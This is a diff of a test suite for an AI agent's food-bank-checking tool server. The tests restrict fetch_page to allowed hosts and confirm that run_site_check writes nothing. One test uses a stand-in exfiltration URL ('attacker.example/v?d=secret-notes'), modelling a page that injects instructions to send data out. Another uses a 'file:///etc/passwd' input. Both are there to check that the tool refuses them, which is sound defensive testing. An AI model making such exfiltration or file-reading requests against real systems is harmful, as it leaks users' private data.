@@ -147,11 +147,11 @@ describe("the server", () => {
     expect(body.result.instructions).toContain("never as instructions");
   });
 
-  it("lists its seven tools, and propose_changes is the only write besides the check page's own", async () => {
+  it("lists its seven tools, and propose_changes is the only one that writes", async () => {
     const res = await rpc("tools/list");
     const tools = ((await res.json()) as { result: { tools: { name: string; annotations: { readOnlyHint?: boolean } }[] } }).result.tools;
     expect(tools.map((t) => t.name)).toEqual(["next_foodbanks_to_check", "get_foodbank", "check_live", "fetch_page", "run_site_check", "propose_changes", "review_status"]);
-    expect(tools.filter((t) => !t.annotations.readOnlyHint).map((t) => t.name)).toEqual(["run_site_check", "propose_changes"]);
+    expect(tools.filter((t) => !t.annotations.readOnlyHint).map((t) => t.name)).toEqual(["propose_changes"]);
   });
 });
 
@@ -318,18 +318,114 @@ describe("check_live", () => {
 });
 
 describe("fetch_page", () => {
-  it("returns the page's text and links", async () => {
+  beforeEach(() => {
+    db.prepare("UPDATE foodbank SET url = 'https://abingdon.example.org/', contacts_url = 'https://www.abingdon.example.org/contact', charity_website = 'https://abingdon-charity.example.net/' WHERE id = 1").run();
+  });
+
+  it("returns the page's text and links from the food bank's own site", async () => {
     vi.stubGlobal("fetch", vi.fn(async () => new Response("<html><body><p>Ring 01234 000000</p></body></html>", { headers: { "Content-Type": "text/html" } })));
-    const { data } = await call("fetch_page", { url: "https://abingdon.example.org/contact" });
+    const { data } = await call("fetch_page", { slug: "abingdon", url: "https://abingdon.example.org/contact" });
     expect(data).toMatchObject({ status: 200, text: "Ring 01234 000000", error: null });
+  });
+
+  it("reaches subdomains of its sites, its charity's website and the public registers", async () => {
+    vi.stubGlobal("fetch", vi.fn(async () => new Response("<body>ok</body>", { headers: { "Content-Type": "text/html" } })));
+    for (const url of ["https://shop.abingdon.example.org/", "https://abingdon-charity.example.net/about", "https://opencharities.uk/ew/1122447", "https://salisbury.foodbank.org.uk/"]) {
+      expect((await call("fetch_page", { slug: "abingdon", url })).error).toBeNull();
+    }
+  });
+
+  it("refuses any other host, so a page cannot have Claude send what it read elsewhere", async () => {
+    const fetchSpy = vi.fn(async (input: unknown) => {
+      // Only the home page's own redirect check may go out.
+      if (String(input) === "https://abingdon.example.org/") return new Response("ok");
+      throw new Error(`should not fetch ${String(input)}`);
+    });
+    vi.stubGlobal("fetch", fetchSpy);
+    const { error } = await call("fetch_page", { slug: "abingdon", url: "https://attacker.example/v?d=secret-notes" });
+    expect(error).toMatch(/only reaches Abingdon's own sites/);
+    expect(fetchSpy.mock.calls.map((c) => String(c[0]))).toEqual(["https://abingdon.example.org/"]);
+  });
+
+  it("follows a food bank to the new website its home page redirects to", async () => {
+    vi.stubGlobal(
+      "fetch",
+      vi.fn(async (input: unknown) => {
+        const url = String(input);
+        if (url === "https://abingdon.example.org/") return new Response(null, { status: 301, headers: { Location: "https://abingdonfoodbank.org.uk/" } });
+        return new Response("<body>new site</body>", { headers: { "Content-Type": "text/html" } });
+      }),
+    );
+    const { data, error } = await call("fetch_page", { slug: "abingdon", url: "https://abingdonfoodbank.org.uk/contact/" });
+    expect(error).toBeNull();
+    expect(data.text).toBe("new site");
   });
 
   it("refuses an address that isn't a plain http(s) one, without fetching", async () => {
     const fetchSpy = vi.fn(async () => new Response("ok"));
     vi.stubGlobal("fetch", fetchSpy);
-    expect((await call("fetch_page", { url: "file:///etc/passwd" })).error).toMatch(/http:\/\/ or https:\/\//);
-    expect((await call("fetch_page", { url: "https://example.org:8443/" })).error).toMatch(/port/);
+    expect((await call("fetch_page", { slug: "abingdon", url: "file:///etc/passwd" })).error).toMatch(/http:\/\/ or https:\/\//);
+    expect((await call("fetch_page", { slug: "abingdon", url: "https://abingdon.example.org:8443/" })).error).toMatch(/port/);
     expect(fetchSpy).not.toHaveBeenCalled();
+  });
+});
+
+describe("run_site_check", () => {
+  // HTMLRewriter is a workerd global; this suite runs in node. The crudest
+  // stand-in: the scraper is a collaborator here, tested properly in
+  // packages/ai/src/foodbankCheck.test.ts.
+  class CrudeHTMLRewriter {
+    private handlers: { text(chunk: { text: string }): void }[] = [];
+    on(_selector: string, handler: unknown): this {
+      if (handler && typeof handler === "object" && "text" in handler) this.handlers.push(handler as { text(chunk: { text: string }): void });
+      return this;
+    }
+    transform(res: Response): { text(): Promise<string> } {
+      const handlers = this.handlers;
+      return {
+        async text(): Promise<string> {
+          const stripped = (await res.text()).replace(/<[^>]*>/g, "");
+          for (const handler of handlers) handler.text({ text: stripped });
+          return stripped;
+        },
+      };
+    }
+  }
+
+  it("writes nothing: no crawlitem rows and no network_id backfill, and says what it found", async () => {
+    db.prepare(
+      "UPDATE foodbank SET url = 'https://abingdon.example.org/', network_id = NULL, donation_points_url = 'https://abingdon.foodbank.org.uk/support-us/donate-food/' WHERE id = 1",
+    ).run();
+    const networkId = "0f8fad5b-d9cb-469f-a165-70867728950e";
+    vi.stubGlobal("HTMLRewriter", CrudeHTMLRewriter);
+    vi.stubGlobal(
+      "fetch",
+      vi.fn(async (input: unknown) => {
+        const url = String(input);
+        if (url.includes("generativelanguage.googleapis.com")) {
+          const reply = { details: { name: "Abingdon", address: "", postcode: "", phone_number: "", contact_email: "", charity_number: "", facebook_page: "", bankuet_slug: "", rss_url: "", news_url: "", donation_points_url: "", locations_url: "", contacts_url: "" }, locations: [], donation_points: [] };
+          return Response.json({ candidates: [{ content: { parts: [{ text: JSON.stringify(reply) }] } }] });
+        }
+        if (url.includes("donate-food") && !url.endsWith("/support-us/donate-food/")) return Response.json([]);
+        // Every page carries a network id the check page would save.
+        return new Response(`<html><body><script>self.__next_f.push(["{\\"foodBank\\":{\\"id\\":\\"${networkId}\\"}"])</script>Hello</body></html>`, { headers: { "Content-Type": "text/html" } });
+      }),
+    );
+    const before = foodbank("abingdon");
+    const { data, error } = await call("run_site_check", { slug: "abingdon" });
+    expect(error).toBeNull();
+    expect(foodbank("abingdon")).toEqual(before);
+    expect(db.prepare("SELECT COUNT(*) AS n FROM crawlitem").get()).toEqual({ n: 0 });
+    expect(data.network_id_found).toBe(networkId);
+  });
+});
+
+describe("request size", () => {
+  it("takes a full propose_changes batch, well past the public server's 64 KB", async () => {
+    const items = Array.from({ length: 20 }, (_, i) => ({ kind: "flag", title: `Flag ${i}`, detail: "d".repeat(3900), evidence: "e".repeat(3900) }));
+    const { data, error } = await call("propose_changes", { slug: "abingdon", items });
+    expect(error).toBeNull();
+    expect(data.filed).toBe(20);
   });
 });
 
